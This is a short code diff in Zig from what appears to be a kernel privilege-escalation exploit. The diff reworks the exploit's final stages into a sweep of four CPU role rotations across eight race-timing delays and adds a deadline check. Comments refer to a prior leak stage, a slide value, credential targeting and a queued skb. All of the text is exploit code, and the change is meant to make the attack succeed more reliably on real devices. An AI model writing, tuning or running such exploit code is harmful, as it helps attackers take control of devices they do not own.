@@ -144,18 +144,19 @@ fn runPhase(ph: Phase, cpus: [4]u32, filter: []const net.SockFilter, slide: u64,
     }
     root.clearTrace();
 
-    // Start the final stages with the same CPU role rotation and delay the
-    // leak stage just succeeded with (old=cpus[0], morph=cpus[1], v=cpus[2],
-    // q=cpus[3], delay=EXP_DELAY), then sweep shorter/longer delays across
-    // all four rotations.  The previous order started at rotation 2 and its
-    // delay sweep never retried rotation 0 at delay 20, so a device whose
-    // working timing was exactly the leak configuration missed every final
-    // stage with rmem=1088 (the V skb left queued).
-    const FINAL_STAGES: u32 = 12;
+    // Sweep the full (rotation x delay) grid around the tuned window: each
+    // delay is tried with all four CPU role rotations before moving on, so a
+    // single gate-ok timing does not depend on the paired zigzag ordering.
+    // 4 rotations * 8 delays = 32 stages; gate misses are cheap and retryable.
+    const FINAL_DELAYS = [_]u32{ 20, 22, 18, 24, 16, 26, 14, 28 };
     var fstage: u32 = 0;
-    while (fstage < FINAL_STAGES) : (fstage += 1) {
+    while (fstage < FINAL_DELAYS.len * 4) : (fstage += 1) {
+        if (fstage != 0 and s.expired()) {
+            log.eprint("[-] phase={s} deadline reached at stage {d}\n", .{ @tagName(ph.mode), fstage });
+            break;
+        }
         const r = fstage % 4;
-        const sdelay = leakStageDelay(EXP_DELAY, SWEEP_STEP, fstage);
+        const sdelay = FINAL_DELAYS[(fstage / 4) % FINAL_DELAYS.len];
         log.print("[*] phase={s} final stage {d} delay={d} cpu_rot={d}\n", .{ @tagName(ph.mode), fstage, sdelay, r });
         switch (root.runStage(ph.mode, fstage, b, sdelay, filter, cpus[r], cpus[(r + 1) & 3], cpus[(r + 2) & 3], cpus[(r + 3) & 3], slide, cred, ph.mb_target, false)) {
             .ok => {
